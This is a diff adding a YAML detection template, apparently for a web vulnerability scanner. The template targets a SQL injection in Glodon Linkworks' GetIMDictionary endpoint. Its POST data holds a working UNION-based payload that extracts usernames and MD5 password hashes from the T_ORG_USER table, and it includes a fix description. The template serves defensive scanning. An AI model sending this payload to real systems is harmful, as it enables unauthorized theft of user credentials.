@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-glodon-getimdictionary-sqli
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: "/Webservice/IM/Config/ConfigService.asmx/GetIMDictionary"
+    Headers: "Content-Type: application/x-www-form-urlencoded"
+    PostData: "key=1' UNION ALL SELECT top 1 concat(F_CODE,':',F_PWD_MD5) from T_ORG_USER --"
+    AdditionalParams: ''
+    Remark: "key 参数拼接 SQL，union 注出用户 MD5 口令"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -100
+    Target: body
+    Condition: regex
+    Content: |-
+      [0-9a-f]{32}
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: '9.1'
+Fingerprint: 广联达Linkworks
+Lang:
+  - csharp
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 广联达 Linkworks GetIMDictionary SQL注入漏洞
+    Description: |
+      广联达 Linkworks /Webservice/IM/Config/ConfigService.asmx/GetIMDictionary 的 key 参数直接拼入 SQL，可 union 注出 T_ORG_USER 表中用户名与 MD5 口令。
+      判定依据：响应为 result XML，正常响应不含 32 位十六进制串，注入成功后包含用户口令 MD5（32 位 hex），正则命中即证明注入成立。
+      已知边界：T_ORG_USER 表为空时不命中。
+    Solution: |
+      对 key 参数做参数化查询改造；限制 ConfigService.asmx 的外部访问。
+  en:
+    Name: Glodand Linkworks GetIMDictionary SQL Injection
+    Description: |
+      The key parameter of GetIMDictionary is concatenated into SQL, allowing UNION extraction of user names and MD5 hashes from T_ORG_USER. Detection: a normal response contains no 32-char hex string; the injected response contains the MD5 hash, matched by regex.
+      Known limits: no hit when the table is empty.
+    Solution: |
+      Use parameterized queries; restrict access to ConfigService.asmx.
